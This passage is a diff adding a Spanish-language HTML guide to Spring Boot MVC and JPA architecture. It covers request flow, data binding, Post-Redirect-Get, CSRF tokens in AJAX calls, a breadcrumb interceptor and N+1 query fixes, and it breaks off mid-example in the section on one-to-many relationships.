@@ -1,0 +1,1881 @@
+<!DOCTYPE html>
+<html lang="es">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Guía Maestra de Arquitectura Spring Boot 2.7 | Documentación Técnica</title>
+    <style>
+        :root {
+            --primary-color: #6db33f;
+            --secondary-color: #a8dadc;
+            --text-color: #e0e0e0;
+            --bg-color: #121212;
+            --main-bg: #1e1e1e;
+            --code-bg: #2d2d2d;
+            --code-text: #f8f8f2;
+            --border-color: #333;
+            --sidebar-width: 280px;
+            --sidebar-bg: #181818;
+            --link-color: #6db33f;
+        }
+
+        body {
+            font-family: 'Inter', 'Segoe UI', sans-serif;
+            line-height: 1.6;
+            color: var(--text-color);
+            background-color: var(--bg-color);
+            margin: 0;
+            display: flex;
+        }
+
+        /* Sidebar Navigation */
+        nav {
+            width: var(--sidebar-width);
+            background: var(--sidebar-bg);
+            height: 100vh;
+            position: fixed;
+            overflow-y: auto;
+            border-right: 1px solid var(--border-color);
+            padding: 20px;
+            box-shadow: 4px 0 10px rgba(0,0,0,0.3);
+        }
+
+        nav h3 {
+            color: var(--primary-color);
+            margin-top: 0;
+            text-transform: uppercase;
+            font-size: 0.85rem;
+            letter-spacing: 2px;
+            font-weight: 800;
+        }
+
+        nav ul {
+            list-style: none;
+            padding: 0;
+        }
+
+        nav li {
+            margin-bottom: 8px;
+        }
+
+        nav a {
+            text-decoration: none;
+            color: #b0b0b0;
+            font-size: 0.9rem;
+            display: block;
+            padding: 6px 10px;
+            border-radius: 4px;
+            transition: all 0.2s ease;
+        }
+
+        nav a:hover {
+            color: var(--primary-color);
+            background: rgba(109, 179, 63, 0.1);
+            transform: translateX(5px);
+        }
+
+        nav .section-title {
+            font-weight: 800;
+            margin-top: 25px;
+            color: var(--primary-color);
+            font-size: 0.75rem;
+            text-transform: uppercase;
+            opacity: 0.7;
+            padding-bottom: 5px;
+            border-bottom: 1px solid rgba(109, 179, 63, 0.3);
+        }
+
+        /* Main Content */
+        main {
+            margin-left: var(--sidebar-width);
+            padding: 60px 80px;
+            max-width: 1100px;
+            background: var(--main-bg);
+            min-height: 100vh;
+            box-shadow: 0 0 20px rgba(0,0,0,0.5);
+        }
+
+        h1 {
+            color: #fff;
+            font-size: 2.5rem;
+            border-bottom: 4px solid var(--primary-color);
+            padding-bottom: 15px;
+            margin-bottom: 40px;
+            font-weight: 900;
+        }
+
+        h2 {
+            color: var(--primary-color);
+            margin-top: 60px;
+            border-left: 6px solid var(--primary-color);
+            padding-left: 20px;
+            font-weight: 800;
+        }
+
+        h3 {
+            color: var(--secondary-color);
+            margin-top: 40px;
+            font-weight: 700;
+        }
+
+        p {
+            margin-bottom: 20px;
+            text-align: justify;
+            color: #ccc;
+        }
+
+        /* Code Blocks */
+        pre {
+            background: var(--code-bg);
+            color: var(--code-text);
+            padding: 20px;
+            border-radius: 12px;
+            overflow-x: auto;
+            font-family: 'Consolas', 'Monaco', monospace;
+            font-size: 0.9rem;
+            border: 1px solid var(--border-color);
+            box-shadow: 0 4px 15px rgba(0,0,0,0.2);
+        }
+
+        code {
+            font-family: 'Consolas', 'Monaco', monospace;
+            background: rgba(255,255,255,0.05);
+            padding: 2px 6px;
+            border-radius: 4px;
+            color: #f1faee;
+        }
+
+        pre code {
+            background: transparent;
+            color: inherit;
+            padding: 0;
+        }
+
+        /* Tables */
+        table {
+            width: 100%;
+            border-collapse: collapse;
+            margin: 30px 0;
+            font-size: 0.9rem;
+            background: rgba(0,0,0,0.1);
+            border-radius: 8px;
+            overflow: hidden;
+        }
+
+        th, td {
+            border: 1px solid var(--border-color);
+            padding: 15px;
+            text-align: left;
+        }
+
+        th {
+            background-color: var(--primary-color);
+            color: #000;
+            font-weight: 800;
+        }
+
+        tr:nth-child(even) {
+            background-color: rgba(255,255,255,0.02);
+        }
+
+        /* Alerts/Boxes */
+        .alert {
+            padding: 20px;
+            margin: 30px 0;
+            border-radius: 8px;
+            border-left: 6px solid;
+            font-weight: 500;
+        }
+
+        .alert-info {
+            background-color: rgba(33, 150, 243, 0.1);
+            border-color: #2196F3;
+            color: #bbdefb;
+        }
+
+        .alert-warning {
+            background-color: rgba(255, 193, 7, 0.1);
+            border-color: #ffc107;
+            color: #ffe082;
+        }
+
+        .alert-danger {
+            background-color: rgba(220, 53, 69, 0.1);
+            border-color: #dc3545;
+            color: #f8d7da;
+        }
+
+        /* Utility */
+        .badge {
+            display: inline-block;
+            padding: 4px 10px;
+            font-size: 0.7rem;
+            font-weight: 900;
+            border-radius: 20px;
+            color: #fff;
+            margin-left: 10px;
+            text-transform: uppercase;
+        }
+        .bg-java { background-color: #007396; }
+        .bg-spring { background-color: #6db33f; }
+        .bg-db { background-color: #f29111; }
+
+        @media (max-width: 900px) {
+            nav { width: 100%; height: auto; position: relative; }
+            main { margin-left: 0; padding: 40px 20px; }
+            body { flex-direction: column; }
+        }
+    </style>
+</head>
+
+<body>
+
+    <nav>
+        <h3>Arquitectura Spring & JPA</h3>
+        <ul>
+            <li class="section-title">Teoría & MVC</li>
+            <li><a href="#intro">1. Visión del Arquitecto</a></li>
+            <li><a href="#mvc-flow">2. El Modelo & Dispatcher Flow</a></li>
+            <li><a href="#binding">3. Data Binding & Comunicación</a></li>
+            <li><a href="#vistas">4. Vistas & Redirecciones (PRG)</a></li>
+
+            <li class="section-title">Persistencia (JPA Expert)</li>
+            <li><a href="#jpa-opt">5. Optimización JPA (N+1)</a></li>
+            <li><a href="#jpa-rel">6. Relaciones & Mapeo Avanzado</a></li>
+            <li><a href="#column-opts">7. Hardening de Modelos (@Column)</a></li>
+            <li><a href="#jpa-adv">8. Proyecciones & Specifications</a></li>
+
+            <li class="section-title">Lógica & Eficiencia</li>
+            <li><a href="#patrones">9. Patrones de Diseño</a></li>
+            <li><a href="#aop">10. Aspectos (AOP)</a></li>
+            <li><a href="#transacciones">11. Transacciones & Propagación</a></li>
+            <li><a href="#java8">12. Modern Java (Stream/Optional)</a></li>
+
+            <li class="section-title">Escalabilidad & Masterclasses</li>
+            <li><a href="#concurrencia">13. Concurrencia & Async</a></li>
+            <li><a href="#escalabilidad">14. Eventos & Comunicaciones</a></li>
+            <li><a href="#security-masterclass">15. Spring Security Masterclass</a></li>
+            <li><a href="#caching-masterclass">16. Caching Masterclass</a></li>
+            <li><a href="#multi-tenant">20. Multi-tenancy Masterclass</a></li>
+            <li><a href="#seguridad">17. Seguridad Hardening (XSS/CSRF)</a></li>
+            <li><a href="#performance">18. Performance & Producción</a></li>
+            <li><a href="#cheat-sheet">19. Cheat Sheet Senior</a></li>
+        </ul>
+    </nav>
+
+    <main>
+
+        <h1>Mastering Spring Architecture: De Junior a Senior Architect</h1>
+        <p><strong>Versión:</strong> 2.0.0 (Spring Boot 2.7+ / Java 8 / Java 17) | <strong>Nivel:</strong> Expert
+            Engineer</p>
+
+        <div class="alert alert-info">
+            <strong>Nota del Arquitecto:</strong> Esta no es una guía de "copiar y pegar". Aquí entendemos los
+            fundamentos. Si no entendés por qué usamos un Proxy o cómo funciona el Contexto de Persistencia, vas a
+            romper todo en producción. <strong>Leé con atención, loco.</strong>
+        </div>
+
+        <!-- SECCIÓN 1: TEORÍA -->
+        <section id="intro">
+            <h2>1. Visión Arquitectónica: El Modelo Mental</h2>
+            <p>Como arquitectos, no vemos "tablas" y "formularios". Vemos <strong>flujos de datos</strong> y
+                <strong>gestión de recursos</strong>. Spring Boot no es magia; es una infraestructura sobre Servlet API
+                que gestiona el ciclo de vida de tus objetos (Beans).
+            </p>
+            <p>La clave de una aplicación mantenible es la <strong>Separación de Incumbencias (SoC)</strong>. Si tu
+                Controller tiene lógica de negocio, estás fallando. Si tu Service conoce detalles de la base de datos,
+                estás fallando. Usamos el patrón de capas para aislar la complejidad.</p>
+        </section>
+
+        <section id="mvc-flow">
+            <h2>2. El Modelo Thread-per-request & Dispatcher Flow</h2>
+            <p>Spring MVC es, por definición, bloqueante. Esto significa que por cada petición HTTP, Tomcat (o Jetty)
+                asigna un <strong>Hilo</strong> de su pool. </p>
+            <div class="alert alert-warning">
+                <strong>Visión Senior:</strong> Si tu hilo se queda esperando 5 segundos por una query lenta o una API
+                externa, ese hilo NO puede procesar otras peticiones. Esto se conoce como <strong>Thread Starvation</strong>.
+            </div>
+            
+            <h3>2.1 El Flujo Interno (DispatcherServlet)</h3>
+            <p>Es fundamental entender que el <code>DispatcherServlet</code> es el corazón del framework. El flujo real de una petición <code>GET /usuarios/123</code> es:</p>
+            <ol>
+                <li><strong>Request Arrival:</strong> Tomcat recibe la petición y la pasa al <code>DispatcherServlet</code>.</li>
+                <li><strong>HandlerMapping:</strong> Spring consulta sus registros para encontrar qué <code>@Controller</code> maneja esa URL.</li>
+                <li><strong>HandlerAdapter:</strong> Prepara los argumentos (resuelve <code>@RequestParam</code>, inyecta <code>Model</code>).</li>
+                <li><strong>Controller Execution:</strong> Se ejecuta tu lógica de negocio. <em>El hilo de Tomcat está bloqueado aquí.</em></li>
+                <li><strong>ModelAndView:</strong> El controller devuelve datos y el nombre de la vista.</li>
+                <li><strong>ViewResolver:</strong> Traduce el nombre lógico a una implementación física (Thymeleaf/JSP).</li>
+                <li><strong>View Render:</strong> Se procesa el HTML y se escribe en el OutputStream.</li>
+            </ol>
+        </section>
+
+        <section id="binding">
+            <h2>3. Data Binding & Comunicación (De HTML a Controller)</h2>
+            <p>El binding es el proceso donde Spring "mapea" los datos que viajan por el cable (HTTP) hacia objetos Java. Entender de dónde viene cada dato es vital para la seguridad y la performance.</p>
+
+            <h3>3.1 Origen de los Datos (Anotaciones)</h3>
+            <table>
+                <thead>
+                    <tr>
+                        <th>Anotación</th>
+                        <th>Origen</th>
+                        <th>Uso en HTML</th>
+                        <th>Carga</th>
+                    </tr>
+                </thead>
+                <tbody>
+                    <tr>
+                        <td><code>@RequestParam</code></td>
+                        <td>Query String / Form params</td>
+                        <td><code>?id=1</code> o Campo <code>input</code></td>
+                        <td>Baja</td>
+                    </tr>
+                    <tr>
+                        <td><code>@PathVariable</code></td>
+                        <td>Segmento de la URI</td>
+                        <td><code>/usuarios/{id}</code></td>
+                        <td>Baja</td>
+                    </tr>
+                    <tr>
+                        <td><code>@ModelAttribute</code></td>
+                        <td>Cuerpo del Formulario</td>
+                        <td><code>&lt;form th:object="..."&gt;</code></td>
+                        <td>Media (Reflexión)</td>
+                    </tr>
+                    <tr>
+                        <td><code>@RequestBody</code></td>
+                        <td>JSON / XML Payload</td>
+                        <td><code>Fetch / Axios / AJAX</code></td>
+                        <td>Alta (Jackson)</td>
+                    </tr>
+                </tbody>
+            </table>
+
+            <h4>3.1.1 @RequestParam vs @PathVariable (Ejemplos Reales)</h4>
+            <pre><code>// 1. PathVariable: Para identificar un recurso único
+@GetMapping("/user/{id}")
+public String porPath(@PathVariable Long id) { ... }
+
+// HTML: link dinámico
+&lt;a th:href="@{/user/{i}(i=${u.id})}"&gt;Ver Perfil&lt;/a&gt;
+
+// 2. RequestParam: Para filtros, búsquedas o formularios simples
+@GetMapping("/buscar")
+public String porQuery(@RequestParam String q) { ... }
+
+// HTML: link con query (?q=juan)
+&lt;a th:href="@{/buscar(q=${criterio})}"&gt;Filtrar&lt;/a&gt;</code></pre>
+
+            <h4>3.1.2 @ModelAttribute & @RequestBody</h4>
+            <pre><code>// 3. ModelAttribute: Mapea campos de un form a un Objeto Java (POJO/DTO)
+@PostMapping("/guardar")
+public String guardar(@ModelAttribute Usuario user) { ... }
+
+// HTML
+&lt;form th:action="@{/guardar}" th:object="${usuario}" method="post"&gt;
+    &lt;input type="text" th:field="*{nombre}" /&gt;
+&lt;/form&gt;
+
+// 4. RequestBody: Para recibir un JSON (ideal para aplicaciones modernas / AJAX)
+@PostMapping("/api/user")
+@ResponseBody
+public ResponseEntity&lt;?&gt; crearJson(@RequestBody UsuarioDTO dto) { ... }
+
+// JS
+fetch('/api/user', {
+    method: 'POST',
+    body: JSON.stringify({ nombre: 'Juan' }),
+    headers: { 'Content-Type': 'application/json' }
+});</code></pre>
+
+            <h3>3.2 Manejo de Inputs Especiales y Sanitización</h3>
+            <p>El manejo de <code>Select</code>, <code>Checkbox</code> y <code>Radio</code> requiere atención especial tanto en el mapeo como en la seguridad.</p>
+            
+            <pre><code>// 1. SELECT (Selección de un ID o Enum)
+&lt;select th:field="*{idPais}"&gt;
+    &lt;option th:each="p : ${listaPaises}" th:value="${p.id}" th:text="${p.nombre}"&gt;&lt;/option&gt;
+&lt;/select&gt;
+
+// 2. CHECKBOX (Mapea a un boolean o List&lt;String&gt;)
+&lt;input type="checkbox" th:field="*{esPremium}" /&gt; ¿Es Premium?
+
+// 3. RADIO BUTTONS (Selección única)
+&lt;div th:each="g : ${generos}"&gt;
+    &lt;input type="radio" th:field="*{genero}" th:value="${g}" /&gt;
+    &lt;label th:text="${g}"&gt;&lt;/label&gt;
+&lt;/div&gt;</code></pre>
+
+            <div class="alert alert-warning">
+                <strong>Estrategia de Sanitización (Hardening):</strong> No confíes en lo que viene del cliente. 
+                <ul>
+                    <li><strong>ID Validation:</strong> Verifica que el ID seleccionado en un <code>&lt;select&gt;</code> pertenezca realmente al usuario o esté activo en la DB.</li>
+                    <li><strong>Trimming:</strong> Usa un <code>@InitBinder</code> para limpiar espacios en blanco automáticamente.</li>
+                </ul>
+            </div>
+            <pre><code>@InitBinder
+public void initBinder(WebDataBinder binder) {
+    // Convierte strings vacíos en null y quita espacios
+    binder.registerCustomEditor(String.class, new StringTrimmerEditor(true));
+}</code></pre>
+
+            <h3>3.3 Manejo de Archivos y Validación de Documentos</h3>
+            <p>El manejo de documentos no es solo subir un archivo; es validar su coherencia de negocio (Metadatos + Contenido).</p>
+            
+            <div class="alert alert-info">
+                <strong>Fundamento Arquitectónico:</strong> Nunca guardes archivos pesados como <code>BLOB</code> en la base de datos (hacen que los backups pesen TB y lentifican los backups). 
+                <strong>Estrategia Senior:</strong> Guarda el archivo en un Storage (S3, Azure Blob, disco) y persiste en DB solo la metadata: descripción, fechas, tipo MIME y la <strong>ruta (path/url)</strong>.
+            </div>
+
+            <h4>3.3.1 Ejemplo de Integración: Entidad Documento</h4>
+            <p>Supongamos un documento con descripción, rando de fechas y el archivo adjunto.</p>
+
+            <pre><code>// 1. DTO de Formulario con Validación
+public class DocumentoForm {
+    @NotBlank @Size(max = 255)
+    private String descripcion;
+
+    @NotNull @DateTimeFormat(pattern = "yyyy-MM-dd")
+    private LocalDate fechaInicio;
+
+    @NotNull @DateTimeFormat(pattern = "yyyy-MM-dd")
+    private LocalDate fechaFin;
+
+    private MultipartFile archivo; // Binario
+}
+
+// 2. Controller con validación de Coherencia
+@PostMapping("/documentos/guardar")
+public String guardarDocumento(@Valid @ModelAttribute("docForm") DocumentoForm form, 
+                               BindingResult result) {
+    
+    // Validación de lógica de negocio (Cross-field)
+    if (form.getFechaFin().isBefore(form.getFechaInicio())) {
+        result.rejectValue("fechaFin", "error.fechas", "La fecha fin debe ser posterior");
+    }
+
+    if (form.getArchivo().isEmpty()) {
+        result.rejectValue("archivo", "error.archivo", "El documento es obligatorio");
+    }
+
+    if (result.hasErrors()) return "form-documento";
+
+    // Guardado (Lógica de Storage)
+    String path = storageService.store(form.getArchivo());
+    documentoRepo.save(new Documento(form.getDescripcion(), ..., path));
+
+    return "redirect:/listado";
+}</code></pre>
+
+            <h4>3.3.2 Requisito en HTML</h4>
+            <p>Para que el navegador envíe los bits del archivo, el formulario debe tener el atributo <code>enctype</code>.</p>
+            <pre><code>&lt;form th:action="@{/documentos/guardar}" th:object="${docForm}" 
+      method="post" enctype="multipart/form-data"&gt;
+    
+    &lt;label&gt;Descripción:&lt;/label&gt;
+    &lt;input type="text" th:field="*{descripcion}" /&gt;
+    
+    &lt;label&gt;Rango de Fechas:&lt;/label&gt;
+    &lt;input type="date" th:field="*{fechaInicio}" /&gt;
+    &lt;input type="date" th:field="*{fechaFin}" /&gt;
+
+    &lt;label&gt;Adjunto (PDF/JPG):&lt;/label&gt;
+    &lt;input type="file" name="archivo" /&gt;
+
+    &lt;button type="submit"&gt;Guardar Documentación&lt;/button&gt;
+&lt;/form&gt;</code></pre>
+        </section>
+
+        <section id="vistas">
+            <h2>4. Manejo de Vistas y Redirecciones (Arquitectura de Flujo)</h2>
+            <p>El manejo de vistas no es solo "devolver un HTML". Es la interfaz entre el estado del servidor y la experiencia del usuario. Un mal manejo aquí rompe la consistencia de los datos en la UI.</p>
+
+            <div id="prg">
+                <h3>4.1 El Patrón PRG (Post-Redirect-Get)</h3>
+                <p>Este es el estándar de oro para formularios. Si un usuario hace un <code>POST</code> y devolvés una vista directamente, el navegador mantiene la URL del POST y el "payload" en memoria. Si el usuario presiona <strong>F5</strong>, el formulario se re-envía. <strong>ERROR FATAL.</strong></p>
+                
+                <div class="alert alert-danger">
+                    <strong>Peligro:</strong> Sin PRG, podés generar cobros duplicados, usuarios registrados dos veces o inconsistencias en DB porque el navegador re-ejecuta el request original.
+                </div>
+
+                <pre><code>// ❌ LA FORMA ERRÓNEA (Sin PRG)
+@PostMapping("/guardar")
+public String guardarMal(Usuario user, Model model) {
+    service.save(user);
+    model.addAttribute("msg", "Guardado!");
+    return "usuario-detalle"; // Si el usuario da F5 aquí, se vuelve a guardar.
+}
+
+// ✅ LA FORMA CORRECTA (PRG)
+@PostMapping("/guardar")
+public String guardarBien(Usuario user, RedirectAttributes flash) {
+    service.save(user);
+    flash.addFlashAttribute("success", "Usuario creado con éxito!");
+    return "redirect:/usuarios/lista"; // Redirigimos a un GET limpio.
+}</code></pre>
+            </div>
+
+            <div id="model-vs-redirect">
+                <h3>4.2 Model vs RedirectAttributes (Flash Attributes)</h3>
+                <p>La gran diferencia radica en el <strong>Ciclo de Vida</strong> de los datos inyectados para la vista.</p>
+
+                <table>
+                    <thead>
+                        <tr>
+                            <th>Herramienta</th>
+                            <th>Vida del Atributo</th>
+                            <th>Mecanismo Interno</th>
+                            <th>Uso Ideal</th>
+                        </tr>
+                    </thead>
+                    <tbody>
+                        <tr>
+                            <td><code>Model</code> / <code>ModelMap</code></td>
+                            <td>1 Request (vía <code>HttpServletRequest</code>)</td>
+                            <td>Forward</td>
+                            <td>Mostrar datos en una vista <code>GET</code> inmediata.</td>
+                        </tr>
+                        <tr>
+                            <td><code>RedirectAttributes</code> (Flash)</td>
+                            <td>2 Requests (vía <code>HttpSession</code> efímera)</td>
+                            <td>Redirect</td>
+                            <td>Mensajes de éxito ("Toast") después de procesar un formulario.</td>
+                        </tr>
+                    </tbody>
+                </table>
+
+                <h4>Ejemplo: Model (GET Estándar)</h4>
+                <p>Se usa cuando querés pintar datos en el mismo "salto" de request.</p>
+                <pre><code>@GetMapping("/perfil")
+public String verPerfil(Model model) {
+    model.addAttribute("usuario", usuarioService.getCurrent());
+    return "perfil"; // Los datos viven solo aquí.
+}</code></pre>
+
+                <h4>Ejemplo: RedirectAttributes (POST-Success)</h4>
+                <p>Se usa para pasar datos "al otro lado" del redirect.</p>
+                <pre><code>@PostMapping("/validar")
+public String validar(Form data, RedirectAttributes flash) {
+    if (data.isValido()) {
+        flash.addFlashAttribute("css", "success");
+        flash.addFlashAttribute("msg", "Todo OK!");
+        return "redirect:/home"; // El dato 'msg' aparecerá en el GET de /home
+    }
+    return "formulario"; // Error de validación: usamos Model implícito
+}</code></pre>
+
+                <div class="alert alert-info">
+                    <strong>Nota Senior:</strong> Los <code>FlashAttributes</code> se guardan en la sesión justo antes del redirect y Spring los limpia AUTOMÁTICAMENTE en el siguiente renderizado. Es un "One-time session storage".
+                </div>
+            </div>
+
+            <div id="redirect-forward">
+                <h3>4.3 Redirect vs Forward: El Viaje de la Petición</h3>
+                <p>Ambos permiten mover al usuario de un lugar a otro, pero de formas técnica y arquitectónicamente opuestas.</p>
+                <table>
+                    <thead>
+                        <tr>
+                            <th>Característica</th>
+                            <th>Redirect (302)</th>
+                            <th>Forward</th>
+                        </tr>
+                    </thead>
+                    <tbody>
+                        <tr>
+                            <td><strong>Mecanismo</strong></td>
+                            <td>Respuesta 302: El server le dice al navegador "andá para allá".</td>
+                            <td>Interno: El server le pasa la posta a otro Servlet.</td>
+                        </tr>
+                        <tr>
+                            <td><strong>URL en Navegador</strong></td>
+                            <td>Cambia a la nueva ruta.</td>
+                            <td>Se mantiene la original.</td>
+                        </tr>
+                        <tr>
+                            <td><strong>Peticiones</strong></td>
+                            <td>Dos (Request 1 y Request 2).</td>
+                            <td>Una sola (todo ocurre en el server).</td>
+                        </tr>
+                        <tr>
+                            <td><strong>Uso Ideal</strong></td>
+                            <td>Después de confirmar un cambio (POST) -> PRG Pattern.</td>
+                            <td>Routing interno, manejo de errores genéricos.</td>
+                        </tr>
+                    </tbody>
+                </table>
+            </div>
+
+            <div id="ajax">
+                <h3>4.4 AJAX, APIs y Peticiones Asíncronas</h3>
+                <p>En el desarrollo moderno, muchas veces no querés recargar la página entera. Usamos **AJAX** (vía Fetch o Axios).</p>
+                
+                <div class="alert alert-warning">
+                    <strong>CSRF en AJAX:</strong> El mayor dolor de cabeza senior. Si usás Spring Security, tenés que inyectar el token en los headers del JavaScript, porque Thymeleaf no lo puede inyectar automáticamente en el JS como lo hace en los forms.
+                </div>
+
+                <pre><code>// 1. Controller que retorna JSON (RESTful)
+@PostMapping("/api/carrito/agregar")
+@ResponseBody
+public ResponseEntity&lt;?&gt; agregar(@RequestBody ItemDTO item) {
+    service.add(item);
+    return ResponseEntity.ok(Map.of("status", "success"));
+}
+
+// 2. JavaScript con Token de Seguridad
+async function sendPost() {
+    const token = document.querySelector("meta[name='_csrf']").content;
+    const header = document.querySelector("meta[name='_csrf_header']").content;
+
+    const response = await fetch('/api/carrito/agregar', {
+        method: 'POST',
+        headers: {
+            'Content-Type': 'application/json',
+            [header]: token // INDISPENSABLE para evitar 403 Forbidden
+        },
+        body: JSON.stringify({ id: 101, cant: 1 })
+    });
+}</code></pre>
+            </div>
+
+            <div id="history">
+                <h3>4.5 Historial de Navegación: Estrategia de Breadcrumbs</h3>
+                <p>¿Cómo rastreamos por dónde pasó el usuario? No es solo el "back" del navegador. En una aplicación empresarial, los <strong>Breadcrumbs</strong> (migas de pan) son esenciales para la orientación espacial del usuario.</p>
+                
+                <div class="alert alert-info">
+                    <strong>Teoría del Interceptor:</strong> A diferencia de un <code>Filter</code> (que es de nivel Servlet y solo ve el Request/Response bruto), un <code>HandlerInterceptor</code> es de nivel Spring. Tiene acceso al <code>Object handler</code>, permitiéndote saber qué método del Controller se va a ejecutar y qué atributos tiene.
+                </div>
+
+                <h4>4.5.1 Implementación del BreadcrumbInterceptor</h4>
+                <p>Usamos la <code>HttpSession</code> para guardar una lista de las últimas URLs. La interfaz <code>Deque</code> es ideal para comportarse como una pila (LIFO).</p>
+
+                <pre><code>@Component
+public class BreadcrumbInterceptor implements HandlerInterceptor {
+
+    @Override
+    public void postHandle(HttpServletRequest request, HttpServletResponse response, 
+                           Object handler, ModelAndView modelAndView) throws Exception {
+        
+        if (modelAndView != null && !isAjaxRequest(request)) {
+            HttpSession session = request.getSession();
+            Deque&lt;String&gt; history = (Deque&lt;String&gt;) session.getAttribute("breadcrumbs");
+            
+            if (history == null) history = new LinkedList&lt;&gt;();
+
+            String currentUrl = request.getRequestURI();
+            
+            // Lógica Senior: No agregar si es la misma que la anterior (F5)
+            if (history.isEmpty() || !history.peekLast().equals(currentUrl)) {
+                if (history.size() > 5) history.removeFirst(); // Limitamos a 5 pasos
+                history.addLast(currentUrl);
+            }
+
+            session.setAttribute("breadcrumbs", history);
+            modelAndView.addObject("crumbs", history);
+        }
+    }
+
+    private boolean isAjaxRequest(HttpServletRequest request) {
+        return "XMLHttpRequest".equals(request.getHeader("X-Requested-With"));
+    }
+}</code></pre>
+
+                <h4>4.5.2 Registro del Interceptor</h4>
+                <p>Para que Spring lo use, debés registrarlo en el contexto de Web MVC.</p>
+                <pre><code>@Configuration
+public class WebConfig implements WebMvcConfigurer {
+
+    @Autowired private BreadcrumbInterceptor breadcrumbInterceptor;
+
+    @Override
+    public void addInterceptors(InterceptorRegistry registry) {
+        registry.addInterceptor(breadcrumbInterceptor)
+                .addPathPatterns("/**")
+                .excludePathPatterns("/css/**", "/js/**", "/images/**", "/api/**");
+    }
+}</code></pre>
+
+                <h4>4.5.3 Visualización en Thymeleaf</h4>
+                <pre><code>&lt;nav aria-label="breadcrumb"&gt;
+    &lt;ol class="breadcrumb"&gt;
+        &lt;li th:each="url : ${crumbs}" class="breadcrumb-item"&gt;
+            &lt;a th:href="${url}" th:text="${#strings.capitalize(url.substring(url.lastIndexOf('/')+1))}"&gt;Página&lt;/a&gt;
+        &lt;/li&gt;
+    &lt;/ol&gt;
+&lt;/nav&gt;</code></pre>
+
+                <div class="alert alert-warning">
+                    <strong>Estrategia de Auditoría Senior:</strong> Para recursos críticos (ej. Finanzas, Datos Personales), más allá de la navegación UI, persistí cada acceso en una tabla de <code>audit_log</code>. 
+                    <strong>Importante:</strong> Hacelo de forma <strong>Asíncrona</strong> (`@Async`) para que el guardado en DB no ralentice el tiempo de respuesta al usuario.
+                </div>
+            </div>
+        </section>
+
+        <!-- SECCIÓN 2: JPA -->
+        <section id="jpa-opt">
+            <h2>5. Optimización JPA: El Problema N+1</h2>
+            <p>El problema N+1 es el asesino silencioso de la performance en aplicaciones empresariales. Ocurre cuando Hibernate no sabe que vas a necesitar los datos de una relación y los carga "bajo demanda" uno por uno.</p>
+
+            <div class="alert alert-danger">
+                <strong>Anatomía del Error:</strong> Imagina que tienes 100 Órdenes. Haces una consulta para traerlas (1 query). Luego, iteras cada orden para mostrar el nombre del Cliente. Si la relación es LAZY, Hibernate disparará una query extra por cada orden para traer a su cliente. Total: <strong>1 + 100 = 101 queries</strong> para una tarea trivial.
+            </div>
+
+            <h3>5.1 La Teoría: El Mesero y la Cocina</h3>
+            <p>Imagina un mesero que tiene que llevar 10 platos a una mesa. El patrón N+1 es como si el mesero fuera a la cocina por 1 plato, volviera a la mesa, y repitiera el viaje 10 veces. <strong>La solución senior es usar una bandeja (JOIN FETCH)</strong> para traer todo en un solo viaje.</p>
+
+            <h3>5.2 Soluciones de Ingeniería</h3>
+
+            <h4>5.2.1 JOIN FETCH (La solución manual)</h4>
+            <p>Modificamos el JPQL para indicarle a Hibernate que limpie el Proxy y traiga los datos reales en el mismo <code>INNER JOIN</code>.</p>
+            <pre><code>// ❌ Hibernate traerá solo las Órdenes (Proxies para Clientes)
+@Query("SELECT o FROM Orden o")
+List&lt;Orden&gt; findAllNormal();
+
+// ✅ Hibernate trae Órdenes y Clientes en un solo SELECT
+@Query("SELECT o FROM Orden o JOIN FETCH o.cliente")
+List&lt;Orden&gt; findAllOptimizado();</code></pre>
+
+            <h4>5.2.2 @EntityGraph (Carga Dinámica)</h4>
+            <p>A veces no quieres ensuciar el Repository con queries manuales. Los EntityGraphs permiten definir qué campos cargar según el método.</p>
+            <pre><code>// En el Repository: Se activa el grafo solo para esta llamada
+@EntityGraph(attributePaths = {"cliente", "detalles"})
+List&lt;Orden&gt; findByEstado(String estado);</code></pre>
+
+            <h4>5.2.3 DTO Projections (Lectura Pura)</h4>
+            <p>Si solo vas a mostrar datos en una tabla, <strong>no cargues entidades</strong>. Las entidades cargan el <code>Persistence Context</code> y usan memoria. Un DTO es un simple POJO liviano.</p>
+            <pre><code>@Query("SELECT new com.app.dto.OrdenReporteDTO(o.id, c.nombre, o.total) " +
+       "FROM Orden o JOIN o.cliente c")
+List&lt;OrdenReporteDTO&gt; findSummary();</code></pre>
+
+            <h4>5.2.4 Batch Fetching (@BatchSize)</h4>
+            <p>Si no puedes usar Fetch Join (por ejemplo, porque tienes múltiples colecciones que causarían un <code>Cartesian Product</code>), usa Batch Size. Hibernate traerá los hijos en "bloques" de N en lugar de 1 por 1.</p>
+            <pre><code>@Entity
+public class Orden {
+    @OneToMany(mappedBy = "orden")
+    @BatchSize(size = 20) // Trae los detalles de 20 órdenes de un solo golpe
+    private List&lt;Detalle&gt; detalles;
+}</code></pre>
+
+            <div class="alert alert-warning">
+                <strong>Senior Tip:</strong> Nunca uses <code>JOIN FETCH</code> con dos o más colecciones (Listas) simultáneamente en la misma query. Esto generará un producto cartesiano masivo que matará la memoria del servidor. Usá <code>Set</code> o <code>@BatchSize</code> en esos casos.
+            </div>
+        </section>
+
+        <section id="jpa-rel">
+            <h2>6. Relaciones JPA y Mapeo Avanzado <span class="badge bg-db">DB</span></h2>
+            <p>El mapeo incorrecto de relaciones es la causa #1 de lentitud en aplicaciones Spring. A continuación, se
+                detallan las estrategias correctas.</p>
+
+            <h3>6.1 @OneToOne (Uno a Uno)</h3>
+            <p>Relación donde una entidad A pertenece exclusivamente a una entidad B.</p>
+            <pre><code>@Entity
+public class Usuario {
+    @Id @GeneratedValue
+    private Long id;
+
+    // Cascade ALL significa que si guardas Usuario, se guarda Perfil automáticamente
+    @OneToOne(cascade = CascadeType.ALL, fetch = FetchType.LAZY)
+    @JoinColumn(name = "perfil_id", referencedColumnName = "id")
+    private Perfil perfil;
+}</code></pre>
+            <p><strong>Nota:</strong> Usar <code>FetchType.LAZY</code> es crítico. Si usas EAGER, cargarás el perfil de
+                todos los usuarios aunque no lo necesites.</p>
+
+            <h3>6.2 @OneToMany / @ManyToOne (Uno a Muchos)</h3>
+            <p>La relación más común. <strong>Regla de oro:</strong> La entidad "Muchos" (el hijo) es la dueña de la
+                relación (<code>owner</code>). La entidad "Uno" (el padre) debe usar <code>mappedBy</code>.</p>
+
+            <pre><code>// Lado del PADRE (Usuario)
+@Entity
+public class Usuario {
+    @Id @GeneratedValue
+    private Long id;
+
+    // mappedBy indica que la columna foreign key está en la tabla 'Pedido'
